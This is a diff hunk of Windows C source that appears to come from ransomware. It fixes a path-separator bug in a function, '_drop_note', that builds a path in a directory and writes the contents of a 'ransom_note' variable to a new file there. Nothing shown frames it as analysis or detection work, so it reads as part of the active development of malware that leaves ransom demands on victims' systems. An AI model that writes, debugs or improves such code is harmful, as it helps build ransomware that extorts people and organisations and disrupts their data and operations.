@@ -489,7 +489,7 @@ void _drop_note(LPCWSTR dir) {
     WCHAR* p = (WCHAR*)_halloc((lstrlenW(dir) + 40) * sizeof(WCHAR));
     if (!p) return;
     lstrcpyW(p, dir);
-    lstrcatW(p, L"\\\\" NOTE_FILE_NAME);
+    lstrcatW(p, L"\\" NOTE_FILE_NAME);
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
         WriteFile(h, ransom_note, lstrlenA(ransom_note), &dwO, 0);
